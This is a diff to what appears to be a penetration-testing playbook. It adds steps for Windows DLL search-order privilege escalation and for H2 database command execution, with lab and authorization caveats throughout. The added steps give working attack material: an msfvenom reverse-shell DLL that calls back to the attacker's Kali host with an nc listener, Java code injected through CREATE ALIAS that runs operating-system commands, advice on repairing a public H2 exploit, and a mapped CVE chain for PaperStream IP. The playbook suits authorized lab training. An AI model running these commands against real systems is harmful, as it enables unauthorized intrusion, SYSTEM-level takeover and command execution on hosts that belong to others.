@@ -145,6 +145,7 @@ Pick one service with a real lead and open its task. An unidentified service ret
 - dns_reported: DNS was reported. DNS-01 asks the resolver. Next: DNS-01.
 - rpc_nfs_reported: RPC/NFS was reported. NFS-01 checks the export. Next: NFS-01.
 - snmp_reported: SNMP was reported. SNMP-01 tests one community. Next: SNMP-01.
+- h2_reported: H2 Console or an H2 TCP service was reported. H2-01 verifies the console and connection path. Next: H2-01.
 - database_reported: A database was reported. DB-01 confirms the engine and login. Next: DB-01.
 - mail_reported: A mail protocol was reported. MAIL-01 confirms protocol and TLS. Next: MAIL-01.
 - smtp_reported: SMTP was reported. SMTP-01 checks users and relay. Next: SMTP-01.
@@ -503,7 +504,7 @@ A scanner string is a hint, not a confirmed version.
 Enter when: a real GET request and its normal value are captured.
 
 ```bash
-curl -sS -i --get '<TARGET_URL>' --data-urlencode '<FIELD>=<BENIGN_VALUE>'
+curl -sS -i -G --data-urlencode '<FIELD>=<BENIGN_VALUE>' '<TARGET_URL>'
 ```
 
 Compare status, body and redirect with the normal value.
@@ -1097,6 +1098,8 @@ KRB5CCNAME='<CCACHE>' impacket-mssqlclient -windows-auth -k -no-pass '<DOMAIN>/<
 Stage the reviewed driver/loader, Incognito, UACME and SharpDPAPI binaries.
 
 Disposable lab with a reset. WIN-01 must confirm host and architecture, WIN-07 both policy hives.
+Installed application leads pass through WIN-06 and WIN-17 before any
+product-specific privilege attempt.
 
 ## WIN-01. Identify this Windows shell
 
@@ -1301,18 +1304,111 @@ Use the WIN-04 backup/verify block, replace the file, start the listener, then `
 
 ## WIN-06. Attribute one application or autorun lead before researching it
 
+Enter when WIN-16 or WIN-02 identifies a third-party directory, executable,
+autorun, service or product name.
+
+Read the uninstall registry directly. Do not query `Win32_Product`; that class
+can start MSI consistency checks and repairs.
+
 ```powershell
-Get-ItemProperty 'HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*','HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*','HKCU:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*' -ErrorAction SilentlyContinue |
-  Where-Object { $_.DisplayName -eq '<APP>' } | Select-Object DisplayName, DisplayVersion, Publisher, InstallLocation
+$roots = @(
+  'HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*',
+  'HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*',
+  'HKCU:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*'
+)
+Get-ItemProperty $roots -ErrorAction SilentlyContinue |
+  Where-Object { $_.DisplayName -like '*<APP>*' } |
+  Select-Object DisplayName, DisplayVersion, Publisher, InstallLocation, UninstallString
 ```
 
-Then check the exact file and parent ACL as in WIN-02.
+When the registry does not name the product, list only the top-level application
+directories and choose one lead:
+
+```powershell
+Get-ChildItem 'C:\Program Files','C:\Program Files (x86)' -Directory -Force |
+  Select-Object FullName, LastWriteTimeUtc
+```
+
+Confirm the exact executable, version and signer. Use a reviewed Sigcheck copy
+only when the file metadata does not report its architecture:
+
+```powershell
+$binary = '<EXACT_EXE>'
+(Get-Item -LiteralPath $binary).VersionInfo |
+  Select-Object FileDescription, ProductName, ProductVersion, FileVersion, CompanyName
+Get-AuthenticodeSignature -LiteralPath $binary |
+  Select-Object Status, StatusMessage, SignerCertificate
+& '<SIGCHECK>' -accepteula -nobanner -a -h $binary
+```
+
+Then check the exact file and parent ACL as in WIN-02. Search for a candidate
+only after recording the product, version, publisher, executable path and
+architecture:
+
+```bash
+searchsploit '<PRODUCT>' '<VERSION>'
+```
 
 | Result | Next |
 | --- | --- |
-| Version, path, named elevated consumer | **WIN-04**, **WIN-05** or the reviewed application route. |
+| Exact version and a service, process, task or autorun consumer | **WIN-17**. |
+| Version-qualified local privilege candidate | Read it with `searchsploit -x`, record its prerequisites, then **WIN-17**. |
+| Writable service or scheduled executable | **WIN-04** / **WIN-05**. |
 | Present, no consumer | **WIN-02** or **PAUSE-COVERAGE**. |
 | Writable, context unknown | **GAP-WINDOWS**. |
+
+## WIN-17. What privileged consumer, trigger and load path does this application expose?
+
+Enter from WIN-06 with one versioned application and one reviewed local
+privilege candidate. Presence and version are not enough. Map the process that
+consumes attacker-controlled input before staging a file.
+
+Find services and running processes whose path belongs to the application:
+
+```powershell
+Get-CimInstance Win32_Service |
+  Where-Object { $_.PathName -like '*<INSTALL_DIRECTORY>*' } |
+  Select-Object Name, State, StartName, ProcessId, PathName
+Get-CimInstance Win32_Process |
+  Where-Object { $_.ExecutablePath -like '*<INSTALL_DIRECTORY>*' } |
+  Select-Object Name, ProcessId, ExecutablePath, CommandLine
+sc.exe qc '<SERVICE_NAME>'
+```
+
+For a DLL search-order candidate, read the machine path in its actual order and
+check only the directory named by the reviewed candidate:
+
+```powershell
+[Environment]::GetEnvironmentVariable('Path','Machine') -split ';'
+icacls '<CANDIDATE_PATH_DIRECTORY>'
+```
+
+For a named-pipe candidate, confirm the documented pipe exists. Do not send
+guessed messages to an unknown privileged protocol:
+
+```powershell
+cmd.exe /c "dir \\.\pipe\"
+```
+
+Record one row for each prerequisite before treating the candidate as usable:
+
+| Field | Required evidence |
+| --- | --- |
+| Product | Exact name, version, publisher and executable path |
+| Consumer | Service or process name, account, state and architecture |
+| Trigger | Reviewed action, request, pipe message, task or file-open event |
+| Load | Exact missing DLL or file name, required export and search order |
+| Write | One directory in that search order writable by the current token |
+| Recovery | Destination was absent, or its original bytes and ACL are backed up |
+
+| Result | Next |
+| --- | --- |
+| Privileged consumer, reviewed trigger, missing DLL name and writable search directory all match | **WPRIV-11**. |
+| Writable service binary instead of a missing DLL | **WIN-04**. |
+| Scheduled consumer | **WIN-05**. |
+| Named pipe exists but its message format or owner is unknown | **GAP-WINDOWS**; do not fuzz it. |
+| Architecture, export or search order does not match | **PAUSE-COVERAGE**. |
+| Product present with no privileged consumer | **WIN-02**. |
 
 ## WIN-07. Are both AlwaysInstallElevated policy gates enabled?
 
@@ -1644,6 +1740,75 @@ Mimikatz equivalent: `dpapi::cred /in:"<FILE>"`. A masterkey is needed for a dif
 | Plaintext credential | **AD-03** or **WIN-10**. |
 | Blob needs another user's masterkey | Record the file; **GAP-ACCESS**. |
 | No files | **WIN-03**. |
+
+## WPRIV-11. Can one reviewed application load a DLL from a writable search path?
+
+Enter from WIN-17 only when the exact product version, privileged consumer,
+trigger, missing DLL name, search order, writable directory, required exports
+and process architecture all match. Use a disposable lab with a reset path.
+
+Before building, record the consumer and destination again:
+
+```powershell
+sc.exe qc '<SERVICE_NAME>'
+icacls '<WRITABLE_SEARCH_DIRECTORY>'
+if (Test-Path -LiteralPath '<DESTINATION_DLL>') { throw 'destination exists; stop' }
+```
+
+Build or select a reviewed DLL for the consumer's architecture, then verify its
+format, exports and hash on Kali. If the advisory requires a named export and it
+is absent, rebuild from reviewed source instead of relying on load-time side
+effects:
+
+```bash
+msfvenom -p '<MATCHING_WINDOWS_PAYLOAD>' LHOST='<KALI_IP>' LPORT='<LPORT>' -f dll -o '<DLL_NAME>'
+file '<DLL_NAME>'
+objdump -p '<DLL_NAME>' | sed -n '/Export Table/,+40p'
+sha256sum '<DLL_NAME>'
+python3 -m http.server '<HTTP_PORT>' --bind '<KALI_IP>'
+```
+
+Start the listener before staging:
+
+```bash
+nc -lvnp '<LPORT>'
+```
+
+Stage to a new temporary path, verify the hash, then copy it under the exact
+missing DLL name in the confirmed writable search directory:
+
+```powershell
+Invoke-WebRequest 'http://<KALI_IP>:<HTTP_PORT>/<DLL_NAME>' -OutFile '<STAGE_DLL>' -ErrorAction Stop
+(Get-FileHash -LiteralPath '<STAGE_DLL>' -Algorithm SHA256).Hash
+Copy-Item -LiteralPath '<STAGE_DLL>' -Destination '<DESTINATION_DLL>'
+```
+
+Run only the reviewed application-specific trigger. A service restart, named
+pipe message, task run and file-open event are not interchangeable:
+
+```powershell
+& '<REVIEWED_TRIGGER>' '<ARGUMENTS>'
+```
+
+In a callback, attribute the host and token before collecting the named
+objective:
+
+```cmd
+hostname
+whoami /all
+```
+
+Remove the staged and destination DLLs after the result is recorded. If the
+loaded DLL is locked, do not force-stop an unrelated service; keep
+**PAUSE-RECOVERY** until the approved reset or service recovery releases it.
+
+| Result | Next |
+| --- | --- |
+| SYSTEM callback on the assigned host and files removed | **WIN-01**. |
+| `Bad Image`, wrong machine type or missing export | Remove the files; return to **WIN-17** for architecture and export evidence. |
+| Trigger reached the consumer but no callback arrived | Remove the files; **PAUSE-COVERAGE** with the listener and trigger output. |
+| Destination became locked or service behaviour changed | **PAUSE-RECOVERY**. |
+| No writable directory in the real search order | **WIN-02**. |
 
 # adcs
 
@@ -2555,6 +2720,7 @@ mariadb --no-defaults --protocol=tcp --connect-timeout=5 --host='127.0.0.1' --po
 | --- | --- |
 | PostgreSQL `psql` prompt | **DB-19**. |
 | MySQL or MariaDB prompt | **DB-15**. |
+| H2 Console or an H2 JDBC URL | **H2-01**. |
 | Engine is MSSQL with an ODBC client | **DB-03**. |
 | Oracle listener identified | **DB-21**. |
 | Password or account denied | **NET-05**. |
@@ -2594,6 +2760,172 @@ Check `SHOW GRANTS` or `Ssl_cipher` only when the next decision needs them.
 | Server identity differs | **PAUSE-ROUTE**. |
 
 The question set follows the [source checklist](../references/checklist.md).
+
+# h2
+
+One observed H2 Console or H2 TCP service on an authorized endpoint. The web
+console usually listens on 8082 and the native TCP server on 9092, but the
+response is authoritative. The H2 Console can connect to other JDBC databases,
+so its login page alone does not prove that the application uses H2.
+
+## H2-01. Is this the H2 Console and which connection path is exposed?
+
+Enter when a scan reports H2, a Java database console, or an HTTP service on a
+likely console port.
+
+Fingerprint the observed port:
+
+```bash
+nmap -Pn -sV -p '<PORT>' --script http-title '<TARGET_IP>'
+```
+
+When the port answers HTTP, keep the page for one review:
+
+```bash
+curl -sS --max-time 10 'http://<TARGET_IP>:<PORT>/' -o h2-console.html
+grep -Eni 'H2 Console|org\.h2\.Driver|jdbc:h2:' h2-console.html
+```
+
+Use `https://` with the assigned CA and certificate hostname when the endpoint
+offers TLS. Do not replace a certificate failure with `-k`. Remove the saved
+page after recording the result:
+
+```bash
+rm -i h2-console.html
+```
+
+| Result | Next |
+| --- | --- |
+| H2 Console login form or session page | **H2-02**. |
+| H2 TCP service on the observed port | **H2-02** with the supplied JDBC URL and identity. |
+| HTTP page without H2 markers | **WEB-01**. |
+| Product or version only | **EXP-01** for one candidate review; version text is not proof of an execution path. |
+| Refused, timeout or TLS failure | **NET-03** or **PAUSE-ROUTE**. |
+
+## H2-02. Can the observed H2 identity establish and inspect a session?
+
+Use the JDBC URL and identity supplied by the application, lab, or console
+configuration. A URL beginning with `jdbc:h2:` selects H2. Do not invent a file
+path or create a new database unless the authorized lab route specifically
+calls for that write.
+
+At an authenticated H2 SQL prompt or Console query panel, send each statement
+separately:
+
+```sql
+SELECT H2VERSION(), CURRENT_USER;
+SHOW SCHEMAS;
+SHOW TABLES;
+SELECT * FROM INFORMATION_SCHEMA.USERS;
+```
+
+H2 1.x commonly reports an `ADMIN` column, while later releases may use
+different information-schema column names. Read the returned headings instead
+of assuming one version's layout.
+
+| Result | Next |
+| --- | --- |
+| Authenticated administrator in an authorized disposable lab database | **H2-03**. |
+| Application schemas or tables | Read only the small set relevant to the application, then return to **NET-05**. |
+| New, empty database | Record that it is separate from the application database; **H2-03** only when the lab authorizes an alias test. |
+| Login or database-open error | Keep the exact JDBC error; **GAP-ACCESS** or **PAUSE-ROUTE**. |
+| H2 version only | **EXP-01** for a version-qualified candidate, then return here. |
+
+## H2-03. Can this H2 administrator run one bounded command through CREATE ALIAS?
+
+Enter only in an authorized disposable lab database with an administrator
+session. `CREATE ALIAS` compiles Java in the H2 JVM and commits the new alias.
+Rollback does not remove it or undo an external process.
+
+First prove the alias right without starting a process:
+
+```sql
+CREATE ALIAS IF NOT EXISTS OWB_PROPERTY FOR 'java.lang.System.getProperty';
+CALL OWB_PROPERTY('os.name');
+CALL OWB_PROPERTY('java.version');
+DROP ALIAS IF EXISTS OWB_PROPERTY;
+```
+
+If the lab calls for operating-system command execution, create one alias that
+chooses the target's shell and merges standard error into standard output:
+
+```sql
+CREATE ALIAS OWB_EXEC AS $$
+String owbExec(String command) throws java.io.IOException {
+  boolean windows = System.getProperty("os.name").toLowerCase().contains("win");
+  String shell = windows ? System.getenv("ComSpec") : "/bin/sh";
+  if (windows && (shell == null || shell.isEmpty())) shell = "cmd.exe";
+  String[] argv = windows
+    ? new String[] {shell, "/c", command}
+    : new String[] {shell, "-c", command};
+  java.util.Scanner scanner = new java.util.Scanner(
+    new ProcessBuilder(argv).redirectErrorStream(true).start().getInputStream()
+  ).useDelimiter("\\A");
+  return scanner.hasNext() ? scanner.next() : "";
+}
+$$;
+CALL OWB_EXEC('whoami');
+DROP ALIAS IF EXISTS OWB_EXEC;
+```
+
+| Result | Next |
+| --- | --- |
+| OS identity returned | Record the H2 JVM account; **EXP-01** for the next authorized action. |
+| Alias compiles but command output is empty or the client parser fails | **H2-04**. |
+| Alias creation denied | The session is not an H2 administrator; return to **H2-02**. |
+| Java compilation error | Keep the exact compiler and H2 version; **PAUSE-COVERAGE**. |
+| Alias left behind after an error | Drop only the alias created by this task before continuing. |
+
+## H2-04. Did Exploit-DB 45506 fail, or did its output parser fail?
+
+The `h2-shell$` prompt in `45506.py` is an operating-system command wrapper,
+not an H2 SQL prompt. Do not append a SQL semicolon. `show;` is passed to Java
+as an executable name or argument, not as an H2 statement.
+
+The PoC calls Java `Runtime.exec(String)` without a command shell. Use a native
+executable, or name the shell when the check needs shell parsing. On Windows:
+
+```text
+cmd.exe /c whoami
+C:\Windows\System32\whoami.exe
+```
+
+On Linux:
+
+```text
+/usr/bin/id
+```
+
+Pipes, redirection, environment expansion, and shell built-ins need
+`cmd.exe /c` on Windows or `/bin/sh -c` on Linux. A trailing semicolon becomes
+part of the submitted command; the wrapper does not treat it as SQL syntax.
+
+`45506.py` scrapes one fixed HTML table fragment. If that fragment is absent,
+its local `split(...)[1]` raises `list index out of range` even when H2 returned
+a useful SQL or Java error. In a local copy of the PoC, print the raw response
+inside `execve()` immediately after its `requests.post()` call:
+
+```python
+print(f"HTTP {r.status_code}")
+print(r.text[:4000])
+```
+
+Run one identity command again and read the H2 response before changing the
+payload.
+
+| Raw response | Meaning and next |
+| --- | --- |
+| Identity output is present | Target execution worked; the PoC HTML parser is stale. Use **H2-03** or repair only the parser. |
+| `IOException` or command-not-found text | The target could not resolve that executable. Use the full path or the correct target shell, then retry once. |
+| SQL syntax or quoting error | The wrapper broke the `CALL EXECVE(...)` statement. Use the Console query panel at **H2-03**. |
+| Permission or alias error | Recheck the H2 identity at **H2-02**. |
+| Only the PoC's `list index out of range` text | No target conclusion is possible until the raw HTTP response is visible. |
+
+The PoC's `Shell succeeded` line only means its alias-creation response did not
+contain one specific `NullPointerException` string. It does not prove that a
+later command ran. The PoC also creates a new database and an `EXECVE` alias;
+record that write and remove the alias or lab database when the exercise allows
+cleanup.
 
 # oracle
 
@@ -6613,7 +6945,16 @@ The scheduled variant adds a trigger, not a different recovery rule.
 
 ## WIN-06. What decides this step?
 
-A version matters only with a consumer and an execution context.
+A version matters only with a consumer and an execution context. The uninstall
+registry and file metadata identify applications without invoking
+`Win32_Product` and its MSI repair side effects.
+
+## WIN-17. What decides this step?
+
+A local application candidate needs one complete chain: exact version,
+privileged consumer, documented trigger, attacker-controlled input, matching
+architecture and a recovery path. A writable directory outside the consumer's
+real search order proves nothing.
 
 ## WIN-07. What decides this step?
 
@@ -6844,6 +7185,24 @@ A Medium label with admin membership means filtered admin.
 
 DPAPI files decrypt only with the owning user's masterkey.
 
+## WPRIV-11. What decides this step?
+
+DLL search-order escalation works only when a privileged consumer requests an
+exact DLL name and reaches a directory writable by the current token before a
+trusted copy. The trigger and architecture belong to the consumer, not the host
+operating system.
+
+PaperStream IP is one worked mapping, not a general DLL rule:
+
+| Field | PaperStream IP 1.42.0.5685 |
+| --- | --- |
+| Consumer | `FJTWSVIC`, running as SYSTEM |
+| Trigger | Message `ChangeUninstallString` sent to `FjtwMkic_Fjicube_32` |
+| Missing load | `UninOldIS.dll` from the machine `PATH` search order |
+| Write gate | One earlier `PATH` directory writable by the current user |
+| Architecture | Match the PaperStream service process, commonly 32-bit |
+| Reference | [CVE-2018-16156 / EDB-49382](https://www.exploit-db.com/exploits/49382) |
+
 ## DNS-01. What decides this step?
 
 A DNS answer can be negative; `REFUSED` is not absence.
@@ -6903,6 +7262,37 @@ The engine is confirmed before a client and one identity are used.
 ## DB-02. What decides this step?
 
 Role and metadata are read before any data or right is assumed.
+
+## H2-01. What decides this step?
+
+The default web-console port is 8082 and the native TCP port is 9092, but a
+banner and page markers decide the service. The Console is a JDBC client and
+can point at a non-H2 database. The [H2 tutorial](https://www.h2database.com/html/tutorial.html)
+documents the Console, JDBC login fields, and default web port.
+
+## H2-02. What decides this step?
+
+The JDBC URL selects the database. Opening a new H2 file proves only that the
+Console can create one; it does not authenticate to the application's existing
+database.
+
+## H2-03. What decides this step?
+
+H2 documents [`CREATE ALIAS`](https://h2database.com/html/commands.html#create_alias)
+as an administrator command that commits immediately. The alias runs in the
+database JVM, so its operating-system identity is the JVM account. H2's
+[security guidance](https://h2database.com/html/security.html) states that alias
+code can read and write with the JVM's filesystem access. Drop the test alias
+explicitly.
+
+## H2-04. What decides this step?
+
+[Exploit-DB 45506](https://www.exploit-db.com/exploits/45506) reads only the
+spawned process's standard output, invokes `Runtime.exec(String)` without a
+shell, and extracts the result from one fixed HTML fragment. Its
+`list index out of range` message is a Python parsing error, not an H2 verdict.
+Inspect the raw response before changing commands or assuming the exploit
+failed.
 
 ## DB-06. What decides this step?
 
